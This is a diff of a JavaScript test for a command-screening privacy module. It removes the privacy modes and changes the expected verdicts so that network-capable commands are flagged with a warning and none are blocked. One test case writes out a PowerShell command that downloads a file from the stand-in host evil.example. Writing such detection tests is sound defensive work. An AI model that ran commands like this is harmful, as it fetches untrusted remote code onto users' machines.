@@ -5,34 +5,31 @@ const os = require('node:os');
 (async () => {
   let failures = 0;
   const check = (label, ok, extra = '') => { console.log(`${ok ? 'PASS' : 'FAIL'} ${label}${extra ? ' — ' + extra : ''}`); if (!ok) failures++; };
-  privacy.init({ mode: 'lan', dataDir: os.tmpdir(), save: async () => {} });
+  privacy.init({ dataDir: os.tmpdir() });
+  // 4.1 beta 5: no privacy modes. A command that can reach the network is flagged, so its approval says so; nothing is
+  // blocked here.
   const cases = [
-    // command, lan verdict, strict verdict, connectors verdict
-    ['npm test', 'allow', 'allow', 'allow'],
-    ['git status', 'allow', 'allow', 'allow'],
-    ['git commit -m "fix"', 'allow', 'allow', 'allow'],
-    ['dir /b', 'allow', 'allow', 'allow'],
-    ['npm install', 'block', 'block', 'warn'],
-    ['npm i lodash', 'block', 'block', 'warn'],
-    ['git push origin main', 'block', 'block', 'warn'],
-    ['curl https://example.com/data.json', 'block', 'block', 'warn'],
-    ['curl http://192.168.1.20:8080/health', 'warn', 'block', 'warn'],
-    ['curl http://localhost:3000/api', 'warn', 'warn', 'warn'],
-    ['powershell -c "Invoke-WebRequest https://evil.example/x -OutFile x"', 'block', 'block', 'warn'],
-    ['pip install requests', 'block', 'block', 'warn'],
-    ['python -m pip install pandas', 'block', 'block', 'warn'],
-    ['ollama pull qwen3', 'block', 'block', 'warn'],
-    ['npx create-react-app x', 'block', 'block', 'warn'],
-    ['copy a.txt \\\\fileserver\\share\\', 'warn', 'block', 'warn'],
-    ['echo curling is a sport', 'allow', 'allow', 'allow']
+    ['npm test', 'allow'],
+    ['git status', 'allow'],
+    ['git commit -m "fix"', 'allow'],
+    ['dir /b', 'allow'],
+    ['npm install', 'warn'],
+    ['npm i lodash', 'warn'],
+    ['git push origin main', 'warn'],
+    ['curl https://example.com/data.json', 'warn'],
+    ['curl http://192.168.1.20:8080/health', 'warn'],
+    ['curl http://localhost:3000/api', 'warn'],
+    ['powershell -c "Invoke-WebRequest https://evil.example/x -OutFile x"', 'warn'],
+    ['pip install requests', 'warn'],
+    ['python -m pip install pandas', 'warn'],
+    ['ollama pull qwen3', 'warn'],
+    ['npx create-react-app x', 'warn'],
+    ['copy a.txt \\\\fileserver\\share\\', 'warn'],
+    ['echo curling is a sport', 'allow']
   ];
-  for (const mode of ['lan', 'strict', 'connectors']) {
-    await privacy.setMode(mode);
-    const col = { lan: 1, strict: 2, connectors: 3 }[mode];
-    for (const c of cases) {
-      const r = await privacy.checkCommand(c[0]);
-      check(`[${mode}] ${c[0]} → ${c[col]}`, r.verdict === c[col], `got ${r.verdict}${r.reasons.length ? ' (' + r.reasons.join('; ') + ')' : ''}`);
-    }
+  for (const c of cases) {
+    const r = await privacy.checkCommand(c[0]);
+    check(`${c[0]} → ${c[1]}`, r.verdict === c[1], `got ${r.verdict}${r.reasons.length ? ' (' + r.reasons.join('; ') + ')' : ''}`);
   }
   console.log(failures ? `${failures} FAILED` : 'ALL PASS');
 })();
